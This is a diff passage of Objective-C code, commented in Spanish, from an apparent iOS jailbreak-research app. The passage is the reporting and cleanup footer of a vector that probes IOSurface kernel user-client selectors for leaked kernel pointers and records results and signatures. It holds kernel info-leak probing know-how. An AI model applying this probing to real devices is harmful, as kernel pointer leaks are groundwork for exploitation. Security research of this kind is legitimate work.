+        results[@"vec93_ledger_mismatch"]  = @(f93_ledger_mismatch);
+        results[@"vec93_canary_cells"]     = @(f93_canary_cells);
+        results[@"vec93_accepted_cells"]   = @(f93_accepted_cells);
+        results[@"vec93_accepted_capacity"] = @(f93_accepted_capacity);
+        results[@"vec93_malformed_cells"]  = @(f93_malformed_cells);
+        results[@"vec93_retB_over_cap"]    = @(f93_retB_over_cap);
+
+        // Contadores terminales de la corrida. La tabla 7.1 se los asigna al Autor 1, pero el
+        // Autor 1 escribe las regiones 1 y 2, que se EJECUTAN antes que V2, V3 y V4: en ese punto
+        // del programa estos valores todavia no existen. Publicarlos ahi dejaria en el corpus un
+        // vec93_calls_made=3 junto a un verdict que dice C2116, es decir, el fichero
+        // contradiciendose a si mismo. El pie los publica con el valor FINAL, que es el unico que
+        // concuerda con la cadena verdict que el propio pie acaba de construir.
+        results[@"vec93_calls_made"]       = @(f93_calls_made);
+        results[@"vec93_elapsed_ms"]       = @((int)q93_elapsed_ms());
+        results[@"vec93_budget_exhausted"] = @((int)q93_budget_exhausted);
+        results[@"vec93_aborted_by_stop"]  = @((int)q93_aborted_by_stop);
+        results[@"vec93_canary_broken"]    = @((int)q93_canary_broken);
+        results[@"vec93_ledger_cells"]     = @(f93_ledger_cells);
+
+        results[@"verdict"] = f93_verdict;
+        // La interfaz imprime esta clave en su linea de cabecera (ResearchView.swift:1131).
+        // -1 significa NO EVALUADO, no "menos una anomalia": no hubo dos procesos distintos con la
+        // misma rejilla que comparar. La linea de log de abajo lo dice con palabras para que nadie
+        // lea el -1 de la cabecera como una medida.
+        results[@"anomalies"] = @(f93_cross_differ);
+
+        results[@"vec93_method"] = @"JB93 mide BYTES, no codigos de retorno. Cada bufer de salida se "
+            "repinta entero con un veneno conocido inmediatamente antes de CADA llamada; un byte que "
+            "vuelve distinto del veneno lo escribio el kernel, por construccion. El canal se recorre "
+            "barriendo la TRIPLETA de aridad (escalares de entrada, bytes de struct de entrada, "
+            "capacidades de salida), no solo el tamano de salida: IOUserClient2022::dispatchExternalMethod "
+            "devuelve kIOReturnBadArgument por cinco caminos distintos (selector fuera de rango mas los "
+            "cuatro chequeos de aridad) ANTES de tocar el bufer de salida, de modo que barrer una sola "
+            "forma reproduce el artefacto de JB90-E en vez de medirlo. La compuerta de admisibilidad "
+            "exige al menos un kern_return_t distinto de 0xE00002C2 en un selector en rango antes de "
+            "interpretar ningun bufer devuelto; sin eso, cero bytes distintos del veneno es NO EVALUADO, "
+            "nunca cero fugas.";
+
+        // ---- Lo que JB93 NO MIDE, explicito --------------------------------------------------
+        // Un vector que solo publica lo que midio deja al lector rellenar el resto. Esta lista
+        // existe para que el silencio tenga forma.
+        results[@"vec93_not_measured"] = @[
+            @"JB93 no busca el slide de KASLR ni lo infiere. No existe en este vector ninguna variable bestPtr, bestKernPtr ni kaslrSlide.",
+            @"Un cero de bytes operativos NO es evidencia de ausencia de fugas si vec93_admissible es 0. En ese caso el canal nunca se abrio y no se midio nada.",
+            @"V1 certifica el DETECTOR via sysctlbyname, que NO es IOKit. No dice nada sobre si IOConnectCallMethod escribe.",
+            @"Los predicados de banda clases 1 y 2 son los del corpus. Los seis unicos punteros de kernel de IOSurface publicados jamas (iOS 14.6, A11/A9) FALLAN los dos. La clase 5 los captura pero es triaje derivado de otro silicio y otra version: se reporta, nunca se cuenta.",
+            @"Todo valor que solo entra en banda DESPUES del strip de PAC es CANDIDATO. No cuenta como acierto y no alimenta ninguna compuerta.",
+            @"No existe ninguna tabla publica de selectores de IOSurfaceRootUserClient para iOS 17, 18, 26 ni 27. Los nombres que el corpus asocia a numeros concretos vienen de iOS 11 a 16 y la numeracion se movio entre versiones. Ningun selector de este barrido tiene nombre confirmado en 27.0.",
+            @"Los selectores 9, 11, 17 y 18 de IOSurfaceRoot NO se llaman en ninguna etapa: escriben, borran o registran estado. El 11 del scaler SI se llama; las listas de exclusion son por objetivo.",
+            @"JB93 no escribe en ninguna superficie, no fija ninguna propiedad y no mapea memoria. Todo bufer de entrada va a ceros.",
+            @"La region examinada es la capacidad DECLARADA, no outputStructCnt devuelto. Lo que el kernel declara haber escrito se registra aparte y no recorta el examen.",
+            @"La comparacion entre procesos solo es valida contra un fichero cuya huella de rejilla coincide. Un fichero en cuarentena (FAIL_WRONG_RUN) no aporta ni una celda.",
+            @"Este aparato esta en iOS 27.0 con CVE-2026-112477 (carrera en IOSurface, corregida en 27.2) sin parchear. Por eso JB93 corre en un solo hilo. JB93 no intenta disparar esa carrera y no mide nada sobre ella.",
+            @"diffS cuenta RANURAS de ocho bytes que difieren del veneno, no bytes. Al pasarlo a bytes se multiplica por 8, que es una COTA SUPERIOR: una ranura en la que el kernel escribio un solo byte cuenta como ocho. vec93_total_diff_bytes es por tanto un maximo por el lado de los escalares, exacto por el lado del struct.",
+            @"Las listas de exclusion excluyen NUMEROS de selector, no comportamientos, y en iOS 27.0 ningun numero tiene nombre confirmado. Lo que acota el riesgo es estructural: una llamada por (selector, forma), tope de 32 invocaciones por selector, y todo bufer de entrada a ceros.",
+            @"La huella de rejilla resume CONSTANTES, no el calendario ejecutado. Dos corridas con la misma huella pueden tomar ramas distintas y producir claves distintas sin que cambie ni un byte del kernel: por eso solo_ahora y solo_antes no cuentan como candidatos a fuga.",
+            @"vecQ1_nc_overrun_bytes mide bytes movidos FUERA de la capacidad declarada por los controles negativos. Si no es cero, es un hallazgo sobre el driver y NO invalida la corrida; el arnes solo se declara roto cuando se mueve algo DENTRO de la region declarada de un control."
+        ];
+
+        // ---- Prosa para el usuario -----------------------------------------------------------
+        log([NSString stringWithFormat:@"JB93: VEREDICTO %@", f93_verdict]);
+        log([NSString stringWithFormat:@"JB93: ADMISIBILIDAD %@ (admisible=%d)",
+             f93_admissibility, f93_admissible]);
+        log([NSString stringWithFormat:@"JB93: llamadas=%ld celdas=%d aceptadas=%d",
+             f93_calls_made, f93_ledger_cells, f93_accepted_cells]);
+        log([NSString stringWithFormat:@"JB93: bytes libro mayor=%ld autotest=%ld operativos=%ld",
+             f93_total_diff_bytes, f93_selftest_bytes, f93_operative_bytes]);
+        log([NSString stringWithFormat:@"JB93: banda clases 1+2=%d candidatos a15=%ld candidatos PAC=%ld",
+             f93_band_hits, f93_cand_a15, f93_cand_pac]);
+        if (f93_operative_bytes < 0L) {
+            log(@"JB93: bytes operativos = -1 significa NO EVALUADO, nunca cero fugas.");
+            if (f93_accepted_cells == 0) {
+                log(@"JB93: ninguna celda en rango contesto algo distinto de 0xE00002C2, asi que el");
+                log(@"JB93: bufer devuelto no es interpretable y su contenido no se cuenta como medida.");
+            } else if (f93_accepted_capacity == 0) {
+                log(@"JB93: hubo aridad aceptada, pero ninguna celda aceptada pidio capacidad de");
+                log(@"JB93: salida: no habia region donde pudiera caber un byte que medir.");
+            } else {
+                log(@"JB93: el detector no quedo certificado o la corrida no llego a publicar V1.");
+            }
+        }
+        if (f93_retB_over_cap > 0) {
+            log([NSString stringWithFormat:
+                 @"JB93: %d celdas DECLARARON haber escrito mas de la capacidad que se les dio.",
+                 f93_retB_over_cap]);
+            log(@"JB93: Eso es lo que el kernel dice de si mismo; el examen sigue acotado a la");
+            log(@"JB93: capacidad declarada y el canario cubre lo que haya mas alla.");
+        }
+        if (f93_cross_differ < 0) {
+            log([NSString stringWithFormat:@"JB93: anomalias = -1 significa NO EVALUADO (%@), no cero fugas.", w93_state]);
+            log(@"JB93: para una comparacion entre procesos hace falta MATAR la app y volver a");
+            log(@"JB93: lanzarla antes de pulsar Bytes93 por segunda vez.");
+        } else {
+            log([NSString stringWithFormat:@"JB93: anomalias = %d celdas difieren entre dos procesos frescos.", f93_cross_differ]);
+        }
+        if (f93_cand_a15 > 0L || f93_cand_pac > 0L) {
+            log(@"JB93: los CANDIDATOS no son aciertos. Un valor que solo entra en banda despues");
+            log(@"JB93: del strip de PAC es indistinguible de un double corriente. Se reportan en");
+            log(@"JB93: el JSON para triaje y no alimentan ninguna compuerta.");
+        }
+        log(@"JB93: ALCANCE: solo lectura. Ninguna escritura de superficie, ninguna propiedad");
+        log(@"JB93: ALCANCE: fijada, ningun selector asincrono, ningun mapeo, un solo hilo.");
+
+        // ---- Pie, en el orden fijo de la seccion 6.5 ------------------------------------------
+        // liberar bufers -> cerrar conexiones -> sig -> keys -> checkpoint -> [OK] -> done.
+
+        // INTEGRACION, Y ERA UNA FUGA DE MEMORIA REAL, NO UN DETALLE DE ESTILO.
+        // Esta pieza liberaba a mano DOS punteros y su comentario afirmaba que los bufers de
+        // ENTRADA son arrays automaticos. Se ha comprobado contra el codigo que de verdad
+        // escribio la Region 1: hay CINCO reservas de malloc, no dos (q93_out_struct,
+        // q93_out_scalars, q93_in_struct_buf, q93_in_scalars_buf y q93_exam). Liberar dos dejaba
+        // escapar las otras tres, entre ellas q93_exam, que son 4160 bytes por pulsacion de la
+        // tarjeta. La Region 1 ya entrego q93_free_bufs y q93_close_conns, los dos idempotentes
+        // y los dos con la lista correcta; el pie los llama en vez de mantener una segunda copia
+        // de esa lista, que es justo la copia que se habia quedado desfasada.
+        // q93_canary_struct NO se libera ni aqui ni alli: es un puntero INTERIOR a la reserva de
+        // q93_out_struct y pasarlo a free() seria corrupcion del heap.
+        // El handle de dlopen NO se cierra: IOKit ya esta residente (UIKit lo enlaza), cerrarlo
+        // no libera nada y otros vectores guardan punteros que tienen que seguir siendo validos.
+        q93_free_bufs();
+        q93_close_conns();
+
+        // ---- JB93-sig.json: la firma de ESTA corrida, para que la SIGUIENTE pueda compararse ---
+        // Se escribe SIEMPRE, incluso si no se midio nada: un fichero con solo los tres controles
+        // negativos de V1 sigue siendo una referencia valida, y su ausencia haria que la proxima
+        // corrida arrancara otra vez en ABSENT.
+        // Se escribe a traves de isr_checkpoint y no con NSJSONSerialization a pelo porque
+        // +dataWithJSONObject: LANZA una excepcion ante un valor no representable, y una excepcion
+        // aqui se llevaria por delante el checkpoint final y done(). isr_checkpoint pregunta antes
+        // con +isValidJSONObject:, que responde lo mismo sin lanzar.
+        NSDictionary *f93_sig = @{
+            @"schema":           @1,
+            @"grid_fingerprint": (q93_grid_fingerprint != nil) ? q93_grid_fingerprint : @"",
+            @"pid":              @((int)getpid()),
+            @"boottime_sec":     @(q93_boottime_sec),
+            @"ostype":           w93_str(results, @"vec93_ostype", @"UNKNOWN"),
+            @"osrelease":        w93_str(results, @"vec93_osrelease", @"UNKNOWN"),
+            @"accepted_cells":   @(f93_accepted_cells),
+            @"calls_made":       @(f93_calls_made),
+            @"cells":            w93_sig_cell_array
+        };
+        // INTEGRACION: se BORRA el fichero anterior antes de escribir, y solo despues se
+        // comprueba que existe. isr_checkpoint (IOSurfaceResearch.m:163-164) tira el BOOL de
+        // writeToFile: y ni siquiera escribe si la serializacion devolvio nil, asi que un
+        // fileExistsAtPath: a secas certificaba con un 1 el fichero de la corrida ANTERIOR --
+        // y ese 1 es lo unico que le dice a la proxima corrida que tiene con que compararse.
+        // Borrar primero convierte la comprobacion en lo que dice ser: existe porque LA
+        // ESCRITURA DE AHORA lo creo. El riesgo de borrar y no poder escribir es el correcto de
+        // los dos: deja a la siguiente corrida en ABSENT, que es NO EVALUADO, en vez de dejarla
+        // comparando contra un fichero viejo creyendo que es el nuevo.
+        if ([NSJSONSerialization isValidJSONObject:f93_sig]) {
+            [[NSFileManager defaultManager] removeItemAtPath:w93_sig_path error:nil];
+            isr_checkpoint(@"JB93-sig.json", f93_sig);
+            w93_sig_written = [[NSFileManager defaultManager] fileExistsAtPath:w93_sig_path] ? 1 : 0;
+        } else {
+            w93_sig_written = 0;
+            isr_append_log(@"JB93-bytes.log",
+                           @"SIG SKIPPED: el diccionario de firmas no es JSON-representable");
+        }
+        results[@"vecQ4_sig_written"] = @(w93_sig_written);
+        results[@"vecQ4_sig_cells"]   = @(w93_sig_cells);
+        log([NSString stringWithFormat:@"JB93: JB93-sig.json escrita=%d celdas=%d",
+             w93_sig_written, w93_sig_cells]);
+
+        // ---- JB93-keys.json: checkpoint parcial, solo las claves de este vector ---------------
+        // isr_checkpoint corre NSJSONSerialization sobre lo que se le da, y un solo valor no-JSON
+        // dejado en el diccionario compartido por cualquier vector hermano haria que el fichero
+        // completo se perdiera entero -- que es precisamente el registro en disco que un panico
+        // nos dejaria. Este filtra por prefijo y sobrevive a eso.
+        NSMutableDictionary *f93_keys = [NSMutableDictionary dictionary];
+        for (NSString *f93_k in [results allKeys]) {
+            if (![f93_k isKindOfClass:[NSString class]]) { continue; }
+            if ([f93_k hasPrefix:@"vec93_"] || [f93_k hasPrefix:@"vecQ1_"] ||
+                [f93_k hasPrefix:@"vecQ2_"] || [f93_k hasPrefix:@"vecQ3_"] ||
+                [f93_k hasPrefix:@"vecQ4_"]) {
+                f93_keys[f93_k] = results[f93_k];
+            }
+        }
+        isr_checkpoint(@"JB93-keys.json", f93_keys);
+
+        isr_append_log(@"JB93-bytes.log",
+                       [NSString stringWithFormat:@"VEREDICTO: %@ | %@", f93_verdict, f93_admissibility]);
+        isr_append_log(@"JB93-bytes.log", @"===== JB93 bytes: fin =====");
+        isr_checkpoint(@"JB93-bytes-checkpoint.json", results);
+        log(@"JB93: [OK] Completado.");
+        done(results);
+    });
+}
